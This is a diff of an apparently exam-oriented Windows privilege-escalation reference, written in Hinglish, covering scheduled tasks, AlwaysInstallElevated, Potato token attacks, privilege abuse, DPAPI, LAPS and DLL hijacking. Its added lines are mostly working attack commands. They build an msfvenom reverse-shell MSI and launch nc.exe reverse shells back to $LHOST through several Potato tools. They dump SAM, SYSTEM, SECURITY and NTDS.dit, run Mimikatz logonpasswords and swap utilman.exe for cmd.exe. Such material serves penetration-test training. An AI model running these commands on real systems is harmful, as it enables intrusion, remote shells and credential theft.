+Days:                                 Every 1 day(s)</code></pre><p><strong>Woh fields jo path decide karte hain:</strong></p><ul><li><code>TaskName</code> — woh naam jisse tum trigger karte ho aur refer karte ho, yahan <code>\VulnTask</code>.</li><li><code>Task To Run</code> — asal me kya chalta hai. Arguments hatao, phir binary aur uski directory <code>icacls</code> se check karo (13.11). <code>Start In</code> working directory hai — writable working directory DLL ya config plant ki jagah ho sakti hai, binary khud locked down ho tab bhi.</li><li><code>Run As User</code> — kis ke roop me chalta hai. <code>SYSTEM</code> ya <code>Administrator</code> prize hai; named service account lateral move hai; tumhara apna user koi escalation hi nahi hai.</li><li><code>Schedule Type</code>, <code>Start Time</code>, <code>Next Run Time</code> aur <code>Status</code> — kab chalta hai, yahi tumhara trigger hai. <code>Status: Ready</code> aur paas ka Next Run Time matlab wait karna kaam karega. Permission hai to wait karne ke badle abhi trigger karo: <code>schtasks /run /tn "\VulnTask"</code>. <code>Status: Disabled</code> ya trigger mahino door hai to park kar do, jab tak on demand na chala sako.</li></ul><p><strong>Signal reading:</strong> <code>Run As User: SYSTEM</code> plus task binary, script ya directory jo tum likh sakte ho, ye privesc path hai — write ko <code>icacls</code> se prove karo (13.11), original ka backup lo, replace ya plant karo, phir <code>schtasks /run</code> se trigger karo ya schedule ka wait karo. Tumhare apne user se chalta hai, ya binary aur directory locked down hain, to enumerate karte raho.</p></details><details id="ref-13-18-registry-alwaysinstallelevated"><summary>📋 13.5 Registry &amp; AlwaysInstallElevated</summary><p><b>Check karo:</b> dono hives me installer policy, autorun aur Winlogon values, aur writable registry keys jo privileged process use karta hai. <b>Padho:</b> AlwaysInstallElevated ke liye HKCU <b>aur</b> HKLM dono 1 hone chahiye. <b>Signal:</b> woh value jo tum badal sako aur privileged process us par action le.</p><pre class="ref-code"><code class="language-cmd">REM ── ALWAYSINSTALLELEVATED ──────────────────────────────────────
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+REM PRE-CHECK: MSI ke elevate hone se pehle DONO hives 0x1 hone chahiye.
+REM Agar koi value 0x1 nahi hai to abort karo — exploit kaam nahi karega.
+REM Dono = 0x1 → malicious MSI banao (Kali par), use TRANSFER karo, phir install karo:
+REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f msi -o /tmp/evil.msi
+REM   /tmp/evil.msi ko target par transfer karo (§15.2) — e.g. C:\Users\Public\evil.msi par —
+REM   aur msiexec USI directory se chalao. msiexec target par chalta hai, isliye
+REM   file pehle target par honi chahiye; akela msfvenom use wahan kabhi nahi rakhta.
+msiexec /qn /i C:\Users\Public\evil.msi /l*v C:\Users\Public\evil-install.log  # /qn failure par kuch nahi dikhata — log padho: type C:\Users\Public\evil-install.log
+
+REM ── WEAK PERMS WALE AUTORUNS ───────────────────────────────────
+reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+REM Check karo kya koi listed binary writable hai:
+icacls "C:\path\to\autorun.exe"
+REM Agar writable hai → shell se replace karo
+
+REM ── AUTOLOGON CREDENTIALS ──────────────────────────────────────
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName  # password apni domain ya user pairing ke bina bekaar hai
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+REM DefaultPassword outcomes — unhe sahi padho:
+REM   ERROR "The system was unable to find the specified registry key or value"
+REM     = value ABSENT hai (negative result, failed check nahi)
+REM   DefaultPassword    REG_SZ    (empty) = value hai lekin empty hai
+REM   DefaultPassword    REG_SZ    &lt;value&gt; = stored autologon password hai (record karo, andha-dhund reuse mat karo)
+</code></pre></details><details id="ref-13-4-token-impersonation-potato-decision-tree"><summary>POTATO 13.6 Token Impersonation / Potato Attacks</summary><p><b>Check karo:</b> SeImpersonatePrivilege ya SeAssignPrimaryTokenPrivilege, exact build, aur service ya RPC prerequisite. <b>Padho:</b> privilege plus build family decide karta hai. <b>Signal:</b> sabse pehle whoami se validate karo.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ jab prerequisites match karein · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><p><code>[WIN:SEIMPERSONATE]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
 whoami /groups
 # Tree jin prerequisite checks ke baare me poochta hai — unhe YAHAN chalao, chunne se pehle:
-sc query Spooler   # PrintSpoofer ke liye running hona chahiye (13.19 dekho)
+sc query Spooler   # PrintSpoofer ke liye running hona chahiye (13.6 dekho)
 systeminfo | findstr /B /C:"OS Name" /C:"OS Version"   # build family decide karta hai
 # Spooler band + SeImpersonate → GodPotato/RoguePotato/SweetPotato, PrintSpoofer nahi.
 # Koi usable RPC ya service trigger nahi → akela privilege kaafi nahi; aage badho.
@@ -14030,22 +14239,111 @@ Windows build
 Service/RPC prerequisites
         ↓
 Compatible technique chuno
-</code></pre><p>Families ko jaano:</p><pre class="ref-code"><code class="language-text">GodPotato     — invocations 13.19 me hain (Windows 2012+, SeImpersonate)
-PrintSpoofer  — invocations 13.19 me hain (Win10/2016/2019, Spooler chal raha ho)
-RoguePotato   — invocations in 13.19 (Win10 1809+/2019, OXID resolver)
-JuicyPotato   — invocations 13.19 me hain (Win10 1809 se purana, per-build CLSID)
-SweetPotato   — invocations 13.19 me hain (combined EfsRpc aur doosre)
+</code></pre><p>Families ko jaano:</p><pre class="ref-code"><code class="language-text">GodPotato     — invocations 13.6 me hain (Windows 2012+, SeImpersonate)
+PrintSpoofer  — invocations 13.6 me hain (Win10/2016/2019, Spooler chal raha ho)
+RoguePotato   — invocations in 13.6 (Win10 1809+/2019, OXID resolver)
+JuicyPotato   — invocations 13.6 me hain (Win10 1809 se purana, per-build CLSID)
+SweetPotato   — invocations 13.6 me hain (combined EfsRpc aur doosre)
 # Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SweetPotato.
-</code></pre><p>Ye mat maano ki ek Potato har Windows release par kaam karega.</p></details><details id="ref-13-5-named-pipes-ipc"><summary>🔌 13.5 Named Pipes / IPC</summary><p><code>[WIN:PIPE]</code></p><pre class="ref-code"><code class="language-cmd">dir \\.\pipe\
-</code></pre><p>PowerShell:</p><pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
-</code></pre><p>Investigate karo:</p><ul><li>[ ] Pipe name</li><li>[ ] Owning process</li><li>[ ] Security descriptor</li><li>[ ] Client/server role</li><li>[ ] Impersonation</li><li>[ ] Privileged service account</li><li>[ ] Triggerable privileged operation</li></ul><p>Pipe activity ko processes se correlate karne ke liye Procmon/Process Explorer use karo. Sirf pipe ka NAAM privesc path prove nahi kar sakta — finding claim karne se pehle correlate karo:</p><pre class="ref-code"><code class="language-powershell"># Har interesting pipe ko uske owning process aur security descriptor se correlate karo:
-# Sysinternals PipeList (pipelist.exe) pipe name + instances dikhata hai; handle.exe
-# pipe ko uske owning PID se map karta hai; Process Explorer pipe ka process dikhata hai.
-# Unme se koi na ho to pipe name "sirf listed hai — owner/PID/SD unknown" record karo.
-handle.exe -a 2&gt;$null | Select-String '\\.\pipe\'  # -p PID nahi: SAARE pipes unke PIDs ke saath list karta hai, phir filter karo
-Get-Process | Select-Object Id,ProcessName,Path | Sort-Object ProcessName
-# Pipe sirf tab candidate hai jab tum bata sako: owning process + uska account +
-# security descriptor + client/server role + impersonation vyavhaar.</code></pre></details><details id="ref-13-6-dpapi-credential-stores"><summary>🔑 13.6 DPAPI / Credential Stores</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL ENUMERATION</strong> · △ context par nirbhar · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:DPAPI]</code></p><p>Inspect karo:</p><pre class="ref-code"><code class="language-text">Credential Manager
+</code></pre><p>Ye mat maano ki ek Potato har Windows release par kaam karega.</p><span id="ref-13-19-token-impersonation-potato-attacks"></span><h3>Token Impersonation --- Potato Attacks</h3><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · ✓ jab prerequisites match karein · <code>[REQ:LOCAL_SHELL] [REQ:PRIVILEGE] [REQ:EXACT_BUILD]</code></p></blockquote><table><thead><tr><th>Tool</th><th>Windows build</th><th>Prerequisite</th></tr></thead><tbody><tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr><tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler chal raha ho; SeImpersonate</td></tr><tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 aur usse purana</td><td>Exact OS ke liye sahi CLSID; SeImpersonate</td></tr><tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable ho</td></tr><tr><td>SweetPotato</td><td>Combined (EfsRpc aur doosre)</td><td>SeImpersonate; build se matching technique</td></tr></tbody></table><p><b>Pehle validation:</b> har Potato chalao <code>whoami</code> ke saath, kisi bhi reverse shell se pehle — reverse shell sirf tab jab SYSTEM prove ho jaye. Kali par pre-flight (real values — warna Windows sections me $LPORT kabhi runnable command ki tarah export nahi hota): <code>export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1); export LPORT=4444; echo $LHOST $LPORT</code>. Neeche har <code>$LHOST/$LPORT</code> unhi values ko use karta hai.</p><pre class="ref-code"><code class="language-powershell"># ── PRIVILEGES CHECK KARO ──
+whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
+# Ye inke paas hote hain: IIS AppPool, MSSQL Service, Network Service accounts
+
+# ── GODPOTATO (sabse universal — Windows 2012+) ──
+.\GodPotato.exe -cmd "cmd /c whoami"
+# Sirf tab jab whoami SYSTEM prove kare:
+.\GodPotato.exe -cmd "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
+
+# ── PRINTSPOOFER (Windows 10 / Server 2016, 2019) ──
+sc query Spooler    # Running hona chahiye
+.\PrintSpoofer.exe -i -c "cmd /c whoami"
+# Sirf tab jab whoami SYSTEM prove kare — shell line command ke alawa IDENTICAL hai
+# (purani line bina explanation -i gira deti thi; validated form rakho):
+.\PrintSpoofer.exe -i -c "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
+
+# ── JUICYPOTATO (Windows &lt; 10 1809 / Server 2016 aur purana) ──
+# Is exact OS build ke liye CLSID chahiye — {CLSID} placeholder hai, value nahi.
+# Use JuicyPotato CLSID list me dekho (ohpe/juicy-potato repo, CLSID folder):
+# apne systeminfo build se match karti CLSID row chuno, phir use neeche substitute karo.
+# Is file me koi CLSID table record nahi hai — guess mat karo.
+# Sirf whoami se validate karo — persistent admin account mat banao:
+.\JuicyPotato.exe -l 1337 -p "cmd.exe" -a "/c whoami" -t * -c {CLSID-FOR-THIS-BUILD}
+
+# ── ROGUEPOTATO (Windows 10 1809+ / Server 2019) ──
+# 9999 par Kali listener PEHLE — RoguePotato usi se wapas connect karta hai:
+nc -lvnp 9999
+.\RoguePotato.exe -r $LHOST -e "cmd.exe /c whoami" -l 9999  # kisi reverse shell se pehle whoami se PEHLE validate karo
+.\RoguePotato.exe -r $LHOST -e "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd" -l 9999
+
+# ── SWEETPOTATO (combined) ──
+.\SweetPotato.exe -e EfsRpc -p C:\Windows\System32\cmd.exe -a "/c whoami"  # execution line wale hi -e form se validate karo
+dir C:\Users\Public\nc.exe  # exist karna chahiye — pehle transfer karo (§15.2), warna neeche wali line fail hogi
+.\SweetPotato.exe -e EfsRpc -p C:\Users\Public\nc.exe -a "$LHOST $LPORT -e cmd"
+</code></pre><p><strong>Reference:</strong> <a data-pre-exam-only href="https://hacktricks.wiki/windows-hardening/windows-local-privilege-escalation/juicypotato.html" target="_blank" rel="noopener noreferrer">HackTricks — JuicyPotato (Windows local privilege escalation) ↗</a></p></details><details id="ref-13-7-windows-privileges-don-t-stop-at-seimpersonate"><summary>💾 13.7 Windows Privileges --- SeImpersonate Par Mat Ruko</summary><p><b>Check karo:</b> whoami /priv ki har privilege, sirf SeImpersonate nahi. <b>Padho:</b> har privilege is context me exactly kaun sa protected operation deti hai. <b>Signal:</b> woh privilege jiska minimal primitive validate ho jaye — sirf naam exploit nahi hai.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL VALIDATION</strong> · ✓/△ exact enabled privilege par nirbhar · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:PRIV]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
+</code></pre><p>Review karo:</p><pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
+SeAssignPrimaryTokenPrivilege
+SeBackupPrivilege
+SeRestorePrivilege
+SeDebugPrivilege
+SeTakeOwnershipPrivilege
+SeLoadDriverPrivilege
+SeManageVolumePrivilege
+SeCreateSymbolicLinkPrivilege
+</code></pre><p>Har privilege ke liye poochho:</p><blockquote><p>Current context me ye privilege exactly kaunsi protected operation ki ijazat deta hai?</p></blockquote><table><thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead><tbody><tr><td><code>SeImpersonatePrivilege</code></td><td>Client token impersonate karo — Potato decision tree (13.6) dekho; validate karo <code>whoami</code> se, impersonated identity ke roop me.</td></tr><tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Naye process ko primary token assign karo — wahi Potato path; naye process ka token validate karo <code>whoami /all</code>.</td></tr><tr><td><code>SeBackupPrivilege</code></td><td>ACLs bypass karke protected files padho — YAHIN validate karo : <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> phir <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (poore commands 13.7 me hain); ya <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit sirf DC par hota hai — member host par uske peeche mat bhaago.</td></tr><tr><td><code>SeRestorePrivilege</code></td><td>ACLs bypass karke protected files likho — pehle NON-destructively validate karo: protected path par ek test file likho (13.7 dekho), bina test kiye system binary kabhi overwrite mat karo.</td></tr><tr><td><code>SeDebugPrivilege</code></td><td>Doosre processes open/debug karo — <code>whoami /priv | findstr SeDebug</code>, phir <code>tasklist /v</code> aur pehle ek non-LSASS process par process-handle test (13.7 / AD 9.6 LSASS gate dekho).</td></tr><tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Kisi object ki ownership lo — apni banayi test file par validate karo, phir ACL change check karo <code>icacls</code>.</td></tr><tr><td><code>SeLoadDriverPrivilege</code></td><td>Kernel driver load karo — signed driver chahiye. <code>sc create</code> ke liye admin chahiye, jo low-priv user ke paas nahi hota, isliye us tareeke se validate bilkul mat karo. Uske bajaye non-admin check: kya asal me koi vulnerable signed driver present hai? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — koi third-party/unsigned driver nahi = koi path nahi, privilege kuch bhi kahe.</td></tr><tr><td><code>SeManageVolumePrivilege</code></td><td>Volume manage / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> aam users ke liye bhi succeed ho jaate hain, isliye ye kuch prove nahi karte. Koi reliable low-priv validation nahi — park kar do jab tak koi aur primitive na ho.</td></tr><tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Symbolic links banao — validate karo <code>mklink</code> se ek test path par, phir check karo ki koi privileged process use follow karta hai ya nahi (link path kholne wale privileged process ke liye pspy/Procmon). Sirf link banana sirf privilege prove karta hai.</td></tr></tbody></table><span id="ref-13-20-sensitive-privilege-abuse"></span><h3>Sensitive Privilege Abuse</h3><pre class="ref-code"><code class="language-powershell"># ── SeBackupPrivilege → SAM/NTDS dump ──
+# GATE: NTDS.dit sirf domain controller par exist karta hai. Agar ye host
+# DC NAHI hai, to diskshadow ya NTDS block skip karo aur iske badle neeche wale
+# SAM/SYSTEM/SECURITY saves use karo.
+# SIRF DC — diskshadow se dump karo:
+Set-Content -Path C:\Windows\Temp\s.dsh -Value "set context persistent nowriters`nadd volume c: alias tmp`ncreate`nexpose %tmp% z:"
+diskshadow.exe /s C:\Windows\Temp\s.dsh
+robocopy /b z:\Windows\NTDS\ C:\Windows\Temp\ ntds.dit
+# CLEANUP — jo shadow copy tumne banayi use delete karo, warna woh target par rehti hai:
+vssadmin delete shadows /for=C: /quiet
+Set-Content -Path C:\Windows\Temp\delete-shadows.dsh -Value "delete shadows all"  # cleanup file PEHLE banao — neeche wali line uske bina fail hoti hai
+# Agar tumne diskshadow use kiya to uska equivalent: diskshadow.exe /s delete-shadows.dsh
+#   (file me hai: delete shadows all)
+# ntds.dit + SYSTEM Kali par transfer karo (§15.4) → impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+# SeBackup wala koi bhi host — teeno local hives save karo (akela SYSTEM nahi):
+reg save HKLM\SAM C:\Windows\Temp\SAM
+reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
+reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
+# TEENO files Kali par transfer karo (§15.4 — unhe download karo, e.g. Evil-WinRM
+# `download C:\Windows\Temp\SAM SAM` ya §15.2 methods se) — dumped
+# material apne aap Kali tak kabhi nahi pahunchta — phir:
+#   impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# ── SeRestorePrivilege → koi bhi file likho ──
+# Pehle NON-destructively validate karo: protected path par test file likho
+# (e.g. C:\Windows\System32\test-seRestore.txt) aur confirm karo woh
+# land hoti hai — ye system binary chhooe bina privilege prove karta hai.
+# Sirf tab utilman par socho, aur pehle original ka BACK UP lo:
+# GATE: icacls ko write access dikhana chahiye (TrustedInstaller uska owner hai) AUR tumhe
+# RDP ya GUI login-screen access chahiye (Win+U) — dono ke bina ye path park kar do:
+icacls C:\Windows\System32\utilman.exe
+copy C:\Windows\System32\utilman.exe C:\Windows\System32\utilman.exe.bak
+copy C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
+# Windows login screen par → Win+U → SYSTEM ke roop me cmd
+# NOTE: Win+U exam me reachable na ho sakta hai (GUI ya RDP nahi) — agar login-screen
+# access nahi hai, to ye path unusable hai; backup restore karo:
+# copy /y C:\Windows\System32\utilman.exe.bak C:\Windows\System32\utilman.exe
+
+# ── SeDebugPrivilege → LSASS dump karo ──
+# Ye lines Mimikatz ke ANDAR chalti hain — pehle use invoke karo (mimikatz.exe
+# pehle target par transfer karo, §15.2, aur uska hash verify karo):
+.\mimikatz.exe
+privilege::debug
+sekurlsa::logonpasswords
+
+# ── SeLoadDriverPrivilege → kernel driver ──
+# Sach me present vulnerable SIGNED driver file chahiye (13.7 dekho — pehle
+# file + signature check karo; signed driver nahi = path nahi). Agar ek available hai:
+#   1. Driver target par transfer karo (e.g. Capcom.sys) (§15.2).
+#   2. sc create/start se validate mat karo — use admin chahiye, jo low-priv
+#      user ke paas nahi hota. Low-priv check sirf driver presence ya signature hai (upar).
+#   3. Isi driver version ke matching exploit se driver ka vulnerable IOCTL
+#      trigger karo — is file me koi generic trigger record nahi hai.
+#   4. Cleanup: sc stop Capcom; sc delete Capcom; driver file hatao.
+</code></pre></details><details id="ref-13-6-dpapi-credential-stores"><summary>🔑 13.8 DPAPI / Credential Stores / SAM &amp; LSA Secrets</summary><p><b>Check karo:</b> Credential Manager, DPAPI blobs aur masterkeys, browser aur application secrets, saved RDP credentials. <b>Padho:</b> blob sirf apni masterkey aur user ya machine context ke saath kaam ka hai. <b>Signal:</b> zyada privileged identity ka recovered credential, ek in-scope service par validate kiya hua.</p><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL ENUMERATION</strong> · △ context par nirbhar · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:DPAPI]</code></p><p>Inspect karo:</p><pre class="ref-code"><code class="language-text">Credential Manager
 Windows Credential Files
 DPAPI masterkeys
 Browser credential stores
@@ -14091,17 +14389,7 @@ runas /?
 cmdkey /list
 cmdkey /list:DOMAIN   # per-target listing (akela cmdkey /list sirf current logon session cover karta hai)
 runas /user:DOMAIN\user /savecred "cmd.exe /c whoami"
-</code></pre><p>Sirf tab use karo jab exact account aur permitted execution context pakka ho. Milne wali identity verify karo <code>whoami</code> aur <code>whoami /all</code> se; successful process launch se elevated privileges ka andaza mat lagao. Passwords command-line arguments me daalne ya privileged credentials bina zaroorat save karne se bacho.</p><h3>Credential escalation decision points</h3><ul><li>[ ] Kya credential store current user ke liye accessible hai?</li><li>[ ] Kya matching DPAPI master key aur zaroori user/machine context hai?</li><li>[ ] Kya recovered credential kisi alag ya zyada privileged identity ka hai?</li><li>[ ] Kya credential general interactive logon ke bajaye kisi specific service (RDP, SMB, application) tak scoped hai?</li><li>[ ] Kya credential bina broad guessing ke in-scope service par validate ho sakta hai?</li><li>[ ] Kya naye session ke groups, privileges ya profile access alag hain?</li></ul></details><details id="ref-13-7-windows-privileges-don-t-stop-at-seimpersonate"><summary>💾 13.7 Windows Privileges --- SeImpersonate Par Mat Ruko</summary><blockquote><p>✅ <strong>EXAM-COMPATIBLE MANUAL VALIDATION</strong> · ✓/△ exact enabled privilege par nirbhar · <code>[REQ:LOCAL_SHELL]</code></p></blockquote><p><code>[WIN:PRIV]</code></p><pre class="ref-code"><code class="language-cmd">whoami /priv
-</code></pre><p>Review karo:</p><pre class="ref-code"><code class="language-text">SeImpersonatePrivilege
-SeAssignPrimaryTokenPrivilege
-SeBackupPrivilege
-SeRestorePrivilege
-SeDebugPrivilege
-SeTakeOwnershipPrivilege
-SeLoadDriverPrivilege
-SeManageVolumePrivilege
-SeCreateSymbolicLinkPrivilege
-</code></pre><p>Har privilege ke liye poochho:</p><blockquote><p>Current context me ye privilege exactly kaunsi protected operation ki ijazat deta hai?</p></blockquote><table><thead><tr><th>Privilege</th><th>Minimal validation primitive</th></tr></thead><tbody><tr><td><code>SeImpersonatePrivilege</code></td><td>Client token impersonate karo — Potato decision tree (13.4) dekho; validate karo <code>whoami</code> se, impersonated identity ke roop me.</td></tr><tr><td><code>SeAssignPrimaryTokenPrivilege</code></td><td>Naye process ko primary token assign karo — wahi Potato path; naye process ka token validate karo <code>whoami /all</code>.</td></tr><tr><td><code>SeBackupPrivilege</code></td><td>ACLs bypass karke protected files padho — YAHIN validate karo (13.11 me commands nahi hain): <code>reg save HKLM\SAM C:\Windows\Temp\SAM</code> phir <code>reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM</code> (poore commands 13.20 me hain); ya <code>robocopy /b C:\Windows\System32\config\ C:\Windows\Temp\ SAM</code>. NTDS.dit sirf DC par hota hai — member host par uske peeche mat bhaago.</td></tr><tr><td><code>SeRestorePrivilege</code></td><td>ACLs bypass karke protected files likho — pehle NON-destructively validate karo: protected path par ek test file likho (13.20 dekho), bina test kiye system binary kabhi overwrite mat karo.</td></tr><tr><td><code>SeDebugPrivilege</code></td><td>Doosre processes open/debug karo — <code>whoami /priv | findstr SeDebug</code>, phir <code>tasklist /v</code> aur pehle ek non-LSASS process par process-handle test (13.20 / AD 9.6 LSASS gate dekho).</td></tr><tr><td><code>SeTakeOwnershipPrivilege</code></td><td>Kisi object ki ownership lo — apni banayi test file par validate karo, phir ACL change check karo <code>icacls</code>.</td></tr><tr><td><code>SeLoadDriverPrivilege</code></td><td>Kernel driver load karo — signed driver chahiye. <code>sc create</code> ke liye admin chahiye, jo low-priv user ke paas nahi hota, isliye us tareeke se validate bilkul mat karo. Uske bajaye non-admin check: kya asal me koi vulnerable signed driver present hai? <code>Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false -or $_.Manufacturer -notmatch 'Microsoft'}</code> — koi third-party/unsigned driver nahi = koi path nahi, privilege kuch bhi kahe.</td></tr><tr><td><code>SeManageVolumePrivilege</code></td><td>Volume manage / raw disk access — <code>fsutil volume diskfree C:</code> / <code>Get-Volume</code> aam users ke liye bhi succeed ho jaate hain, isliye ye kuch prove nahi karte. Koi reliable low-priv validation nahi — park kar do jab tak koi aur primitive na ho.</td></tr><tr><td><code>SeCreateSymbolicLinkPrivilege</code></td><td>Symbolic links banao — validate karo <code>mklink</code> se ek test path par, phir check karo ki koi privileged process use follow karta hai ya nahi (link path kholne wale privileged process ke liye pspy/Procmon). Sirf link banana sirf privilege prove karta hai.</td></tr></tbody></table></details><details id="ref-13-8-laps-local-administrator-credential-discovery"><summary>🗄️ 13.8 LAPS / Local Administrator Credential Discovery</summary><p><code>[WIN:LAPS]</code></p><p>Ye check karo:</p><pre class="ref-code"><code class="language-text">Windows LAPS
+</code></pre><p>Sirf tab use karo jab exact account aur permitted execution context pakka ho. Milne wali identity verify karo <code>whoami</code> aur <code>whoami /all</code> se; successful process launch se elevated privileges ka andaza mat lagao. Passwords command-line arguments me daalne ya privileged credentials bina zaroorat save karne se bacho.</p><h3>Credential escalation decision points</h3><ul><li>[ ] Kya credential store current user ke liye accessible hai?</li><li>[ ] Kya matching DPAPI master key aur zaroori user/machine context hai?</li><li>[ ] Kya recovered credential kisi alag ya zyada privileged identity ka hai?</li><li>[ ] Kya credential general interactive logon ke bajaye kisi specific service (RDP, SMB, application) tak scoped hai?</li><li>[ ] Kya credential bina broad guessing ke in-scope service par validate ho sakta hai?</li><li>[ ] Kya naye session ke groups, privileges ya profile access alag hain?</li></ul><h3>SAM, SYSTEM, SECURITY aur LSA secrets</h3><p>Local SAM, SYSTEM aur SECURITY hives aur LSA secrets sirf SYSTEM se ya backup-style privilege se padhe ja sakte hain — commands aur gates 13.7 aur 13.12 me hain, aur Kali se dump karna AD phase me covered hai. Member host par NTDS.dit ke peeche mat pado; woh sirf domain controller par hota hai. Recovered local hash ek credential hai: ek service par validate karo, credential ledger me record karo, aur nayi identity se dobara enumerate karo.</p></details><details id="ref-13-8-laps-local-administrator-credential-discovery"><summary>🗄️ 13.9 LAPS / Local Administrator Credential Discovery</summary><p><b>Check karo:</b> LAPS deployed hai ya nahi aur tumhara principal kisi computer object ka password attribute padh sakta hai ya nahi. <b>Padho:</b> relevant computer par read permission hi finding hai, sirf LAPS ka hona nahi. <b>Signal:</b> us machine ka current local-admin password jahan tum pahunch sakte ho.</p><p><code>[WIN:LAPS]</code></p><p>Ye check karo:</p><pre class="ref-code"><code class="language-text">Windows LAPS
 Legacy Microsoft LAPS
 Delegated read permissions
 Computer-object password attributes
@@ -14116,11 +14404,11 @@ impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"  # password prompt
 impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -computer 'HOSTNAME$'
 # Windows equivalent (Windows host par ActiveDirectory module / RSAT chahiye):
 #   Get-LapsADPassword -Identity HOSTNAME$ -AsPlainText  # computer object HOSTNAME$ hai (aakhir me $) — Kali -computer flag wala hi form
-# Read permission nahi = LAPS path nahi, deployment kuch bhi kahe.</code></pre></details><details id="ref-13-9-dll-exe-path-hijacking"><summary>📂 13.9 DLL / EXE / PATH Hijacking</summary><p><code>[WIN:DLL]</code></p><p>Use karo:</p><pre class="ref-code"><code class="language-cmd"># Worked example — binary ya directory ko sc qc / service PathName se apne
+# Read permission nahi = LAPS path nahi, deployment kuch bhi kahe.</code></pre><p><b>gMSA:</b> group managed service account password is check ka AD-side cousin hai — agar tumhara principal gMSA password padh sakta hai, to retrieval aur validation commands AD phase me hain (LAPS / gMSA / DCSync), yahan nahi. Hash use karne se pehle exact gMSA aur ek host ya service relationship confirm karo jo use useful banaye.</p></details><details id="ref-13-9-dll-exe-path-hijacking"><summary>📂 13.10 DLL / EXE / PATH &amp; COM Hijacking</summary><p><b>Check karo:</b> DLL search order, missing DLLs, writable application aur PATH directories, aur COM registrations jo privileged process load karta hai. <b>Padho:</b> Procmon ki NAME NOT FOUND rows us directory me jahan tum likh sakte ho. <b>Signal:</b> privileged process jo trusted location se pehle tumhari location se load kare, reliable trigger ke saath.</p><p><code>[WIN:DLL]</code></p><p>Use karo:</p><pre class="ref-code"><code class="language-cmd"># Worked example — binary ya directory ko sc qc / service PathName se apne
 # candidate se badlo (placeholders kabhi paste mat karo):
 sc qc &lt;SERVICE&gt;  # binary service PathName se nikalo — notepad system binary hai jo hijack nahi ho sakti, aur "Vendor App" banaya hua hai
 icacls "&lt;PathName-from-sc-qc&gt;"  # us output ka exact path, uski directory samet
-</code></pre><p>Procmon me ye dhoondho (poore filter steps 13.21 me hain — wahi filters yahan bhi lagte hain):</p><pre class="ref-code"><code class="language-text">Procmon: Sysinternals se download karo, usi user context me chalao, filters set karo:
+</code></pre><p>Procmon me ye dhoondho (poore filter steps 13.10 me hain — wahi filters yahan bhi lagte hain):</p><pre class="ref-code"><code class="language-text">Procmon: Sysinternals se download karo, usi user context me chalao, filters set karo:
   Process Name is &lt;target-process&gt;
   Result is NAME NOT FOUND
   Result is PATH NOT FOUND
@@ -14136,7 +14424,62 @@ Missing DLLs
 Side-loading
 Unquoted paths
 Writable working directories
